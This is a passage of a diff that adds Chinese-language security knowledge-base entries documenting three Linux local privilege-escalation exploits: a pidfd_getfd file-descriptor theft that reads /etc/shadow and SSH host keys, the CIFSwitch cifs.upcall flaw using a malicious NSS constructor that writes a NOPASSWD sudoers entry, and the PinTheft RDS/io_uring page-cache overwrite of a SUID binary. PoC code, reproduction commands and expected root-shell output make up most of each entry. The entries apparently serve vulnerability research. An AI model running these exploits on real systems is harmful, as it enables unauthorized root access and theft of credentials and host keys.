+    → 父进程枚举 fd 3..31 调用 pidfd_getfd(pidfd, fd, 0)
+    → 命中敏感 fd（/etc/shadow / ssh_host_ed25519_key）
+    → lseek + read 直接读出文件内容
+    → 离线破解 root hash 或伪造 SSH 主机身份
+```
+
+## 5. PoC 分析
+
+### sshkeysign_pwn.c
+
+```c
+// ssh-keysign 先打开 host key 再永久 setuid
+for (int round = 0; round < 500; round++) {
+    pid_t c = fork();
+    if (c == 0) {
+        execl(bin, "ssh-keysign", (char *)NULL);
+        _exit(127);
+    }
+    int pfd = pidfd_open(c, 0);
+    for (int a = 0; a < 30000 && !hit; a++) {
+        for (int i = 3; i < 32; i++) {
+            int s = pidfd_getfd(pfd, i, 0);
+            if (s < 0) continue;
+            // 检查是否命中 SSH host key
+            readlink("/proc/self/fd/<s>", ...);
+            if (strstr(path, "ssh_host_") && strstr(path, "_key")) {
+                lseek(s, 0, SEEK_SET);
+                read(s, buf, sizeof(buf));
+            }
+        }
+    }
+}
+```
+
+### chage_pwn.c
+
+```c
+// chage -l 打开 /etc/shadow 后 setreuid(ruid)
+execl("/usr/bin/chage", "chage", "-l", user, (char *)NULL);
+// 父进程 pidfd_getfd 偷 fd → 读 /etc/shadow → 离线破解 root hash
+```
+
+### vuln_target.c（受控靶标）
+
+```c
+int main() {
+    int fd = open("/etc/shadow", O_RDONLY);  // root 打开
+    setuid(getuid());                          // 降权
+    pause();                                   // 保持 fd 不关闭
+    return 0;
+}
+```
+
+### exploit_vuln_target.c（对照验证）
+
+```c
+// 目标活着时 → pidfd_getfd 返回 EPERM（权限检查正常）
+// 目标 SIGKILL 后 → mm-NULL 窗口 → pidfd_getfd 成功
+kill(c, SIGKILL);
+for (int a = 0; a < 20000 && got < 0; a++) {
+    for (int i = 3; i < 16; i++) {
+        int s = syscall(__NR_pidfd_getfd, pfd, i, 0);
+        ...
+    }
+}
+```
+
+## 6. 复现
+
+```bash
+# 编译
+cd exploit && make
+# 生成: sshkeysign_pwn, chage_pwn, vuln_target, exploit_vuln_target
+
+# 读取 SSH host key
+./sshkeysign_pwn
+
+# 读取 /etc/shadow
+./chage_pwn root
+
+# 受控靶标验证
+sudo install -m 4755 vuln_target /usr/local/bin/vuln_target
+./exploit_vuln_target /usr/local/bin/vuln_target
+```
+
+### 预期输出
+
+```text
+uid=1000  target=/usr/lib/ssh/ssh-keysign
+fd 5 -> /etc/ssh/ssh_host_ed25519_key (round=37 try=812)
+[OPENSSH PRIVATE KEY REDACTED]
+```
+
+### Hits 范围
+
+100–2000 次 spawn。race 不保证一次命中。
+
+## 7. 目标程序 fd 生命周期特征
+
+| 程序 | 打开的文件 | 降权时机 |
+|------|-----------|---------|
+| `ssh-keysign` | `/etc/ssh/ssh_host_*_key` | `permanently_set_uid()` |
+| `/usr/bin/chage -l` | `/etc/passwd` + `/etc/shadow` | `setreuid(ruid, ruid)` |
+
+## 攻击链
+
+```
+1. 选择会先打开 root-only 文件、再降权/退出的 setuid 目标程序
+2. 通过 fork/exec 与同步窗口反复触发目标进程进入 do_exit()
+3. 在 mm 被置空但 fd 表仍可被访问的窗口发起 ptrace/pidfd 相关操作
+4. 利用 mm-NULL 检查绕过，借 /proc/self/fd/<n> 复制目标进程残留 fd
+5. 枚举并确认 fd symlink 指向 /etc/ssh/ssh_host_*_key 或 /etc/shadow
+6. 读取复制到的 fd 内容 → 泄露 root-only 文件
+7. 在修复内核上重复验证，应无法跨过 ptrace 权限检查或无法复制敏感 fd
+```
+
+## Evidence
+
+记录: 目标程序路径、命中 fd 编号、/proc/self/fd/ symlink 目标、泄露文件内容前 200 字节
+
+## MCP 工具映射
+
+| 攻击步骤 | MCP 工具 | 说明 |
+|---------|---------|------|
+| 知识检索 | `kb_router` | 按 fd-theft / pidfd 信号搜索 |
+| 写分析笔记 | `workspace_write_text` | 记录泄露的敏感信息 |
+
+## 参考资料
+
+| 来源 | 链接 |
+|------|------|
+| PoC 仓库 | https://github.com/qualys/CVE-2026-46333 |
+| Jann Horn 2020 FD-theft | https://lore.kernel.org/all/20201016230915.1972840-1-jannh@google.com/ |
+| NVD | https://nvd.nist.gov/vuln/detail/CVE-2026-46333 |
+| poc-lab 源 | https://github.com/Unclecheng-li/poc-lab/tree/main/CVE-2026-46333%20SSH%20Keysign%20pwn |
+
+
+---
+## [general] CIFSwitch：cifs.spnego 身份混淆 → root 权限 NSS 加载
+### CIFSwitch: cifs.spnego Identity Confusion to Root NSS Loading
+URL: https://ling71671.github.io/open-reverselab/kb/general/kernel/04-cifswitch-nss-privesc/
+Source: https://github.com/LING71671/open-reverselab/blob/main/kb/general/techniques/kernel/04-cifswitch-nss-privesc.md
+
+> 利用 cifs.spnego 缺少 vet_description 钩子，伪造 request-key description 诱导 cifs.upcall 以 root 权限进入攻击者 namespace，通过恶意 NSS 模块注入 sudoers 实现提权。
+
+# CIFSwitch：cifs.spnego 身份混淆 → root 权限 NSS 加载（QVD-2026-29453）
+
+## 1. 前置条件
+
+| 条件 | 说明 |
+|------|------|
+| `cifs-utils` | `cifs.upcall` 存在（>= 6.14 重点提及） |
+| request-key 规则 | `/etc/request-key.conf` 或 `/etc/request-key.d/` 存在 `cifs.spnego` → `cifs.upcall` |
+| 用户命名空间 | 非特权 user namespace + mount namespace 可用 |
+| LSM 策略 | AppArmor / SELinux 未阻断 |
+
+## 2. 受影响发行版
+
+Linux Mint 21.3 / 22.3、CentOS Stream 9、Rocky Linux 9、Kali Linux 多版本、AlmaLinux 9.7、SLES 15 SP7 / 16。
+
+## 3. 根因：缺少 vet_description 来源校验
+
+Linux key type 可以实现 `.vet_description` 钩子验证 key description 是否可信。`cifs_spnego_key_type` **缺少该钩子**：
+
+```c
+// 攻击者可调用：
+request_key("cifs.spnego", forged_description, "", KEY_SPEC_SESSION_KEYRING)
+// 内核无法区分真正的 CIFS 内核模块请求 vs 本地用户伪造请求
+```
+
+## 4. 四层利用链
+
+**第一层：伪造 cifs.spnego description**
+
+```text
+ver=0x2;host=example.com;ip4=127.0.0.1;sec=krb5;
+uid=0x0;creduid=0x0;pid=<pid>;upcall_target=app;user=root
+```
+
+关键字段：`pid=<pid>` 指向攻击者控制 namespace 中的触发进程；`upcall_target=app` 诱导 `cifs.upcall` 进入 `switch_to_process_ns(arg->pid)`；`user=root` 触发 root 用户解析 → `getpwuid()` → NSS 路径。
+
+**第二层：root 权限 cifs.upcall 进入攻击者 namespace**
+
+`cifs.upcall` 以 root 运行，根据伪造的 `pid` 字段切换到攻击者控制的进程 namespace。
+
+**第三层：NSS 加载恶意模块**
+
+攻击者在 mount namespace 中绑定伪造的 `/etc/nsswitch.conf` 和 `fakelib`：
+```
+passwd: pwn files
+```
+root 进程调用 `getpwuid()` 时加载 `libnss_pwn.so.2` → constructor 执行。
+
+**第四层：constructor 写入 sudoers 或创建 SUID shell**
+
+```c
+__attribute__((constructor))
+static void pwn_constructor(void) {
+    int fd = open("/etc/sudoers.d/cifs-upcall-poc-<uid>_<pid>",
+                  O_WRONLY | O_CREAT | O_TRUNC, 0440);
+    dprintf(fd, "%s ALL=(ALL:ALL) NOPASSWD: ALL\n", getenv("SUDOERS_USER"));
+}
+```
+
+## 5. 攻击链路
+
+```
+本地低权限用户
+  → 创建 user namespace + mount namespace
+  → 准备伪造 /etc/nsswitch.conf（passwd: pwn files）
+  → 准备恶意 libnss_pwn.so.2
+  → bind mount 覆盖 NSS 配置与模块目录
+  → 构造 forged cifs.spnego description
+  → request_key("cifs.spnego", forged_description, ...)
+  → /sbin/request-key 触发 cifs.upcall
+  → cifs.upcall 以 root 权限进入攻击者 namespace
+  → 降权前调用 getpwuid() → 加载 libnss_pwn.so.2
+  → constructor 写入 /etc/sudoers.d/ 或创建 SUID shell
+  → sudo -n /bin/bash -p → root shell
+```
+
+## 6. PoC 关键路径
+
+```python
+WORKDIR = Path("/tmp") / ("cifs-upcall-sudoers-poc-%s" % RUN_TOKEN)
+FAKELIB_DIR = WORKDIR / "fakelib"
+FAKE_NSSWITCH = WORKDIR / "nsswitch.conf"
+SUDOERS_PATH = "/etc/sudoers.d/cifs-upcall-poc-%s_%s" % (uid, pid)
+```
+
+### 恶意 NSS 模块
+
+```c
+__attribute__((constructor))
+static void pwn_constructor(void) {
+    open(SUDOERS_PATH, O_WRONLY | O_CREAT | O_TRUNC, 0440);
+    dprintf(sudoers_fd, "%s ALL=(ALL:ALL) NOPASSWD: ALL\n", SUDOERS_USER);
+}
+```
+
+### 伪造 description
+
+```text
+ver=0x2;host=example.com;ip4=127.0.0.1;sec=krb5;
+uid=0x0;creduid=0x0;pid=<pid>;upcall_target=app;user=root
+```
+
+## 7. 复现
+
+```bash
+# 前置检查
+command -v cifs.upcall && cifs.upcall -V 2>/dev/null
+grep -R "cifs.spnego" /etc/request-key.conf /etc/request-key.d 2>/dev/null
+unshare -Ur -m true
+
+# 运行 PoC
+cd "QVD-2026-29453 CIFSwitch"
+python3 exploit/exp.py
+```
+
+### 清理
+
+```bash
+sudo rm -f /etc/sudoers.d/cifs-upcall-poc-* \
+  /tmp/cifs_upcall_sudoers_evidence_*.txt \
+  /var/tmp/cifs_upcall_rootsh_*
+rm -rf /tmp/cifs-upcall-sudoers-poc-*/
+```
+
+## 8. 为什么这条链稳定
+
+| 特性 | 说明 |
+|------|------|
+| 不依赖内核地址 | 没有 KASLR / kernel ROP 需求 |
+| 不依赖内存破坏 | 不是 UAF / OOB / race |
+| 利用 root helper | 借系统合法的 `cifs.upcall` 提权 |
+| 关键路径可预检 | PoC 会检查 gcc / sudo / unshare / request-key 规则 |
+
+## Evidence
+
+记录: user/mount namespace 创建结果、bind mount 路径、cifs.upcall 日志、sudoers 写入结果、root shell 输出
+
+## MCP 工具映射
+
+| 攻击步骤 | MCP 工具 | 说明 |
+|---------|---------|------|
+| 知识检索 | `kb_router` | 按 CIFSwitch / cifs.upcall / NSS 信号搜索 |
+| 写分析笔记 | `workspace_write_text` | 记录提权过程 |
+
+## 参考资料
+
+| 来源 | 链接 |
+|------|------|
+| 漏洞披露原文 | https://heyitsas.im/posts/cifswitch/ |
+| 作者 PoC | https://github.com/manizada/CIFSwitch |
+| 上游修复 | https://github.com/torvalds/linux/commit/3da1fdf4efbc490041eb4f836bf596201203f8f2 |
+| 腾讯云通告 | https://cloud.tencent.com/developer/article/2676151 |
+| poc-lab 源 | https://github.com/Unclecheng-li/poc-lab/tree/main/QVD-2026-29453%20CIFSwitch |
+
+
+---
+## [general] RDS zcopy double-free + io_uring dangling struct page*：PinTheft 内核 LPE
+### RDS zcopy Double-Free + io_uring Dangling struct page: PinTheft Kernel LPE
+URL: https://ling71671.github.io/open-reverselab/kb/general/kernel/05-pintheft-io-uring-page-cache/
+Source: https://github.com/LING71671/open-reverselab/blob/main/kb/general/techniques/kernel/05-pintheft-io-uring-page-cache.md
+
+> 组合 RDS zerocopy 错误路径多释放与 io_uring 的 dangling struct page*，通过偷取 FOLL_PIN 1024 引用、释放页面并让 SUID binary 重占，实现页缓存污染写入 SHELL_ELF 提权。
+
+# RDS zcopy double-free + io_uring dangling struct page*：PinTheft 内核 LPE（QVD-2026-27616）
+
+## 1. 前置条件
+
+| 条件 | 说明 |
+|------|------|
+| `CONFIG_RDS` | 启用 RDS 协议族 |
+| `CONFIG_RDS_TCP` | 启用 RDS over TCP（通过 `SO_RDS_TRANSPORT=2` 自动加载） |
+| `CONFIG_IO_URING` | 启用 io_uring |
+| `io_uring_disabled=0` | 系统未禁用 io_uring |
+| 可读 SUID-root binary | `/usr/bin/su`、`/usr/bin/passwd` 等 |
+| x86_64 | 当前内嵌 SHELL_ELF 是 x86_64 ELF |
+
+注：条件基本限定在 Arch Linux 中，作者声明在其他发行版复现难度较大。
+
+## 2. 根因：RDS zerocopy 错误路径多释放 + io_uring  dangling struct page*
+
+### 第一层：RDS zerocopy 错误路径多释放
+
+`rds_message_zcopy_from_user()` 逐页 pin 用户页。如果后续页面 fault，错误路径先 `put_page()` 已 pin 的页面，然后 `rds_message_purge()` 又根据残留的 `op_nents / sg entries` 再走一次 `__free_page()`。
+
+```c
+/*
+ * Bug: rds_message_zcopy_from_user() pins user pages via GUP (FOLL_GET) one
+ * at a time. If a later page faults, the error path put_page()s the already
+ * pinned pages, then rds_message_purge() __free_page()s them again because
+ * op_mmp_znotifier was NULLed but op_nents/sg entries were left intact.
+ */
+```
+
+每次失败的 `sendmsg()` 从第一个页面上偷走一个引用。
+
+### 第二层：FOLL_PIN 1024 引用偏移
+
+`IORING_REGISTER_BUFFERS` 通过 `FOLL_PIN` 固定用户页，refcount 增加 1024（`GUP_PIN_COUNTING_BIAS`）。PoC 让 RDS 失败路径跑 1024 次，偷走全部 pin refs。
+
+### 第三层：munmap 让页面干净释放
+
+页面最后只剩 PTE mapping 那一个正常引用，`munmap(buf, PAGE_SIZE)` 走正常释放路径。页面干净进入 PCP，但 io_uring 的 bvec 数组仍保存着原来的 `struct page *`。
+
+### 第四层：IORING_OP_READ_FIXED 通过 dangling 指针写入
+
+```c
+/*
+ * io_uring keeps the raw struct page* in its bvec array with no liveness
+ * checks. After the page is reclaimed as page cache for a suid binary,
+ * READ_FIXED writes our payload into it through that dangling pointer.
+ */
+```
+
+## 3. 完整攻击链
+
+```
+非特权用户
+  → mmap 两页匿名内存，第二页设为 PROT_NONE guard
+  → io_uring REGISTER_BUFFERS（FOLL_PIN +1024）
+  → IORING_REGISTER_CLONE_BUFFERS（ring2 + daemon 持有 clone）
+  → RDS MSG_ZEROCOPY sendmsg 失败 1024 次（偷走 pin refs）
+  → posix_fadvise(DONTNEED) 驱逐目标 SUID binary 的 page cache
+  → drain PCP + munmap(buf)（目标页释放到 PCP 顶部）
+  → pread(target)（SUID binary 的 page cache 重占同一物理页）
+  → IORING_OP_READ_FIXED（通过 dangling struct page* 写入 SHELL_ELF）
+  → 校验 page cache 是否被污染
+  → execl(target, target, (char *)NULL) → root shell
+```
+
+## 4. PoC 关键设计
+
+| 设计点 | 作用 |
+|--------|------|
+| `FOLL_PIN` 1024 bias | 明确「要偷多少次」目标 |
+| `PROT_NONE` guard page | 稳定触发 RDS zcopy 的后续页面 fault |
+| `IORING_REGISTER_CLONE_BUFFERS` | 阻止 ring cleanup 正常 unpin 破坏重用页面 |
+| daemon 持有 ring2 fd | 让 clone buffer 生命周期跨过主利用流程 |
+| `sched_setaffinity(0)` | 固定 CPU，配合 PCP LIFO 提高同页重占概率 |
+| PCP drain | 清理 per-CPU page list，让目标页更容易被下次分配拿到 |
+| `posix_fadvise(..., DONTNEED)` | 先驱逐目标 SUID 的 page cache |
+| overwrite 后再验证 | 避免直接执行未成功污染的目标 |
+| `MAX_RETRIES = 5` | 页面重占失败时自动重试 |
+
+## 5. 复现
+
+```bash
+# 检查前置条件
+zgrep -E "CONFIG_RDS|CONFIG_RDS_TCP|CONFIG_IO_URING" /proc/config.gz 2>/dev/null
+cat /proc/sys/kernel/io_uring_disabled 2>/dev/null
+
+# 编译
+cd "QVD-2026-27616 PinTheft/exploit"
+gcc -O2 -Wall -Wextra -o exp exp.c
+
+# 运行
+./exp
+```
+
+### 预期输出
+
+```text
+[*] pinned to CPU 0
+[+] found suid target: /usr/bin/su
+[*] backing up /usr/bin/su → /tmp/.backup_su_<pid>
+[*] stealing 1024 refcounts...
+[+] page freed to top of PCP — io_uring retains dangling struct page*
+[*] submitting IORING_OP_READ_FIXED to overwrite page cache...
+[+] verification PASSED — page cache overwritten with SHELL_ELF
+[+] executing /usr/bin/su...
+```
+
+### 清理
+
+```bash
+# 按 PoC 输出的恢复命令
+sudo cp /tmp/.backup_su_<pid> /usr/bin/su && sudo chmod u+s /usr/bin/su
+pkill -f "sleep 99999"
+```
+
+## Evidence
+
+记录: 内核版本、CONFIG 检查、refcount 偷取次数、page cache 校验结果、root shell 输出
+
+## MCP 工具映射
+
+| 攻击步骤 | MCP 工具 | 说明 |
+|---------|---------|------|
+| 知识检索 | `kb_router` | 按 io_uring / RDS / page cache 信号搜索 |
+| 写分析笔记 | `workspace_write_text` | 记录复现过程 |
+
+## 参考资料
+
+| 来源 | 链接 |
+|------|------|
+| 本仓库 PoC | `QVD-2026-27616 PinTheft/exploit/exp.c` |
+| Linux io_uring UAPI | `include/uapi/linux/io_uring.h` |
+| Linux RDS UAPI | `include/uapi/linux/rds.h` |
+| poc-lab 源 | https://github.com/Unclecheng-li/poc-lab/tree/main/QVD-2026-27616%20PinTheft |
 
 
 ---
